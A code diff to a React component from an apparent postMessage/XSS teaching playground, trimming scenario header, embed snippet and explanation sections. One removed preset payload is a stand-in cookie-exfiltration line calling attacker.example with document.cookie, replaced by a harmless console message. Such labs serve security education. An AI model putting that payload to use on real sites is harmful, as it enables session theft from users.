@@ -1,10 +1,7 @@
 "use client";
 
 import { useState } from "react";
-import { findScenario } from "@/entities/scenario";
-import { EmbedSnippet } from "@/features/copy-code";
 import { Log, useLog } from "@/shared/ui";
-import { ScenarioHeader } from "../ScenarioHeader";
 import { useScenarioBody } from "../../model/useScenarioBody";
 
 const PRESET_PAYLOADS: { key: string; data: unknown }[] = [
@@ -17,16 +14,14 @@ const PRESET_PAYLOADS: { key: string; data: unknown }[] = [
   { key: "presetResize", data: { type: "iframe-resizer", height: 99999 } },
   {
     key: "presetScript",
-    data: "fetch('https://attacker.example/exfil?c='+document.cookie)",
+    data: "console.info('xss-playground')",
   },
 ];
 
 export const PostMessageLab = () => {
-  const scenario = findScenario("post-message")!;
   const { lines, push, clear } = useLog();
   const [target, setTarget] = useState("*");
-  const { actions, log, text, explanation, scenarioPage } =
-    useScenarioBody("post-message");
+  const { actions, log, text, scenarioPage } = useScenarioBody("post-message");
 
   const send = (data: unknown) => {
     push(log("sending", { data: JSON.stringify(data), target }));
@@ -40,9 +35,6 @@ export const PostMessageLab = () => {
 
   return (
     <>
-      <ScenarioHeader scenario={scenario} />
-      <EmbedSnippet slug="post-message" />
-
       <h2>{scenarioPage.actions}</h2>
       <div className="kv">
         <div className="k">{text("targetOriginLabel")}</div>
@@ -63,13 +55,6 @@ export const PostMessageLab = () => {
         <button onClick={clear}>{actions("clearLog")}</button>
       </div>
       <Log lines={lines} />
-
-      <h2>{scenarioPage.explanation}</h2>
-      <ul>
-        {explanation.map((html, i) => (
-          <li key={i} dangerouslySetInnerHTML={{ __html: html }} />
-        ))}
-      </ul>
     </>
   );
 };
